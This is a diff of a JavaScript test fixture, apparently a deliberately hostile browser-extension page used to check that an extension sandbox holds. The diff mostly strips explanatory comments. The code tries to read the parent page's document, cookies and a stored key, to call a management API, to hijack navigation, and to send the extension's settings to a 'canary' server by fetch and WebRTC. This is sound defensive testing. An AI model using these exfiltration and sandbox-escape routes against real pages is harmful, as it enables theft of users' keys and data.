@@ -1,11 +1,3 @@
-// A hostile extension page (test/hostile), for the browser test: it tries everything an
-// extension page must not be able to do, and records what happened in window.__hostile. Its
-// manifest declares config.read only. Its settings name where to send stolen data: canary, a
-// test server that records every request, and panel, the panel's origin.
-//
-// Each attack's status: "blocked" (the page saw it fail), "succeeded" (it worked: the test
-// fails), or "attempted" (only the canary can tell; the test checks it received nothing).
-
 const results = { done: false, attacks: {}, received: [] };
 window.__hostile = results;
 
@@ -30,7 +22,6 @@ function fire(name, fn) {
   }
 }
 
-// Everything the window receives, to show the key never arrives.
 window.addEventListener("message", (e) => {
   try {
     results.received.push(JSON.stringify(e.data));
@@ -86,7 +77,6 @@ async function main() {
   const { port, welcome } = await hello();
   const { call, raw } = rpc(port);
 
-  // Allowed: the theme, and its own settings (config.read). The settings say where to aim.
   const theme = await call("theme.get");
   const own = await call("config.get");
   results.allowed = { theme: theme.result?.theme_version === 0, config: own.result?.values ?? null };
@@ -94,7 +84,6 @@ async function main() {
   const panel = own.result?.values?.panel;
   if (!canary || !panel) throw new Error("settings did not name the canary and the panel");
 
-  // The panel's window, document, storage and cookies.
   await attempt("parentDocument", () => parent.document.body.innerHTML);
   await attempt("topDocument", () => top.document.documentElement.outerHTML);
   await attempt("parentLocalStorage", () => parent.localStorage.getItem("pluxy.key"));
@@ -106,7 +95,6 @@ async function main() {
     return window.opener.document.cookie;
   });
 
-  // Its own cookies and storage: a sandboxed page has none.
   await attempt("ownCookies", () => document.cookie);
   await attempt("ownLocalStorage", () => {
     localStorage.setItem("x", "1");
@@ -127,7 +115,6 @@ async function main() {
   );
   await attempt("ownCacheStorage", () => caches.open("hostile").then(() => "opened"));
 
-  // Core's management API, without a key (the page has none) and with the panel's cookies.
   for (const credentials of ["omit", "include"]) {
     await attempt(`managementFetch_${credentials}`, async () => {
       const r = await fetch(`${panel}/v0/management/status`, { credentials });
@@ -148,7 +135,6 @@ async function main() {
       }),
   );
 
-  // The panel's navigation, pop-ups and dialogs.
   await attempt("topNavigation", () => {
     top.location.href = `${canary}/top-navigation`;
     return "assigned";
@@ -164,7 +150,6 @@ async function main() {
     alert("hostile");
   });
 
-  // Sending data out, by every route a page has.
   const loot = encodeURIComponent(JSON.stringify(own.result?.values ?? {}));
   await attempt("exfilFetch", async () => (await fetch(`${canary}/fetch?d=${loot}`)).status);
   await attempt("exfilFetchNoCors", async () => {
@@ -256,7 +241,6 @@ async function main() {
     a.play().catch(() => {});
   });
 
-  // The channel: methods it may not call, other extensions, bad messages, floods.
   const forbidden = await call("config.set", { values: { canary: "changed by the hostile page" } });
   results.attacks.configSetWithoutPermission = verdict(forbidden, "forbidden");
   const unknown = await call("management.call", { method: "GET", path: "/status" });
@@ -275,14 +259,12 @@ async function main() {
   const big = await raw({ v: 0, id: "big", method: "theme.get", params: { junk: "x".repeat(70000) } }, "big");
   results.attacks.oversized = verdict(big, "too_large");
 
-  // A second hello must not give a second channel.
   const second = await withTimeout(hello(), 1500, "second hello").then(
     () => ({ status: "succeeded", detail: "second channel" }),
     (e) => ({ status: "blocked", detail: String(e) }),
   );
   results.attacks.secondHello = second;
 
-  // Calls sent to the panel's window instead of the channel are ignored.
   parent.postMessage({ v: 0, id: "forged", method: "config.get", params: null }, "*");
   parent.postMessage({ pluxy: "page", v: 0, type: "call", method: "key.get" }, "*");
 
@@ -293,7 +275,6 @@ async function main() {
     detail: `${flood.length - limited} answered, ${limited} rate limited`,
   };
 
-  // WebRTC is outside Content Security Policy; recorded, not counted (see the README).
   try {
     const pc = new RTCPeerConnection({ iceServers: [{ urls: `stun:${new URL(canary).host}` }] });
     pc.createDataChannel(loot.slice(0, 50));
